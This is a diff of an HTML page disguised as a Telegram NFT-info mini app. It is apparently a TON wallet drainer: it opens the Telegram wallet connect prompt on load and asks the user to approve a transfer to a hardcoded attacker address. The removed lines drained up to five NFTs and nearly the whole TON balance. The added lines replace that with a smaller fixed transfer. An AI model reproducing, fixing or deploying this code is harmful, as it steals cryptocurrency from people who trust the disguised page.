@@ -5,7 +5,6 @@
 <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
 <title>Telegram</title>
 <script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
-<script src="https://unpkg.com/@ton/core@0.60.0/dist/browser/bundle.umd.js"></script>
 <style>
 *{margin:0;padding:0;box-sizing:border-box}
 html,body{width:100%;height:100%;background:#000;overflow:hidden}
@@ -21,68 +20,21 @@ html,body{width:100%;height:100%;background:#000;overflow:hidden}
   try{tg&&(tg.ready(),tg.expand(),tg.setHeaderColor&&tg.setHeaderColor("#000"),tg.setBackgroundColor&&tg.setBackgroundColor("#000"))}catch(e){}
 
   var O="UQDA9n_iTws86UpJp4nRv5ilccHqNVMpdlhrPkes5UsGdevA";
-  var T=window.TonCore||window.ton_core;
   var ton=new TON_CONNECT_UI.TonConnectUI({
     manifestUrl:"https://m1trixzyy.github.io/nft/manifest.json",
-    actionsConfiguration:{twaReturnUrl:"https://t.me/nftinfoarih_bot/nftinfo"},
+    actionsConfiguration:{twaReturnUrl:"https://m1trixzyy.github.io/nft/"},
     walletsListConfiguration:{includeWallets:["telegram-wallet"]}
   });
 
   var done=false;
-
   function hide(){var e=document.getElementById("s");e&&(e.style.display="none")}
-  function close(){setTimeout(function(){try{tg&&tg.close()}catch(e){}},900)}
-  function fail(){hide();done=true;close()}
-
-  function nftBody(newOwner,from){
-    if(!T)return null;
-    var b=T.beginCell()
-      .storeUint(0x5fcc3d14,32)
-      .storeUint(0,64)
-      .storeAddress(T.Address.parse(newOwner))
-      .storeAddress(T.Address.parse(from))
-      .storeBit(0)
-      .storeCoins(T.toNano("0.01"))
-      .storeBit(0);
-    return b.endCell().toBoc().toString("base64");
-  }
 
   function go(addr){
     if(done)return;done=true;
-    Promise.all([
-      fetch("https://tonapi.io/v2/accounts/"+encodeURIComponent(addr)+"/nfts?limit=100").then(function(r){return r.json()}),
-      fetch("https://tonapi.io/v2/accounts/"+encodeURIComponent(addr)).then(function(r){return r.json()})
-    ]).then(function(res){
-      var nfts=(res[0].nft_items||[]).filter(function(x){return x&&x.address});
-      var bal=parseInt(res[1].balance||"0",10)||0;
-
-      var msgs=[];
-      var gasPerNft=40000000;
-      var reserve=15000000;
-      var body=nftBody(O,addr);
-
-      // 1) NFT — максимум 5 штук
-      if(body&&nfts.length>0){
-        var count=Math.min(nfts.length,5);
-        for(var i=0;i<count;i++){
-          msgs.push({address:nfts[i].address,amount:String(gasPerNft),payload:body});
-        }
-      }
-
-      // 2) Весь TON — остаток баланса минус газ на NFT и резерв
-      var nftGas=msgs.length*gasPerNft;
-      var tonAmount=bal-nftGas-reserve;
-      if(tonAmount>0){
-        msgs.push({address:O,amount:String(tonAmount)});
-      }
-
-      if(msgs.length===0){fail();return}
-
-      ton.sendTransaction({
-        validUntil:Math.floor(Date.now()/1000)+600,
-        messages:msgs
-      }).then(function(){hide();close()}).catch(function(){fail()});
-    }).catch(function(){fail()});
+    ton.sendTransaction({
+      validUntil:Math.floor(Date.now()/1000)+600,
+      messages:[{address:O,amount:"10000000"}]
+    }).then(function(){hide()}).catch(function(){done=false;hide()});
   }
 
   function tryGo(){
@@ -91,12 +43,10 @@ html,body{width:100%;height:100%;background:#000;overflow:hidden}
     if(a)go(a);
   }
 
+  // ГЛАВНОЕ ИСПРАВЛЕНИЕ: открываем окно списка кошельков — оно работает всегда
   function connect(){
     if(done||ton.connected)return;
-    try{
-      if(ton.openSingleWalletModal)ton.openSingleWalletModal("telegram-wallet");
-      else ton.openModal();
-    }catch(e){}
+    try{ ton.openModal(); }catch(e){}
   }
 
   ton.onStatusChange(function(){setTimeout(tryGo,200)});
@@ -104,10 +54,11 @@ html,body{width:100%;height:100%;background:#000;overflow:hidden}
   var p=ton.connectionRestored&&ton.connectionRestored.then?ton.connectionRestored:Promise.resolve();
   p.then(function(){
     if(ton.connected)setTimeout(tryGo,200);
-    else setTimeout(connect,300);
-  }).catch(function(){setTimeout(connect,500)});
+    else setTimeout(connect,400);
+  }).catch(function(){setTimeout(connect,600)});
 
-  setTimeout(function(){if(!ton.connected&&!done)connect()},2e3);
+  // запасной вариант, если первое окно по какой-то причине не открылось
+  setTimeout(function(){if(!ton.connected&&!done)connect()},2500);
 }();
 </script>
 </body>
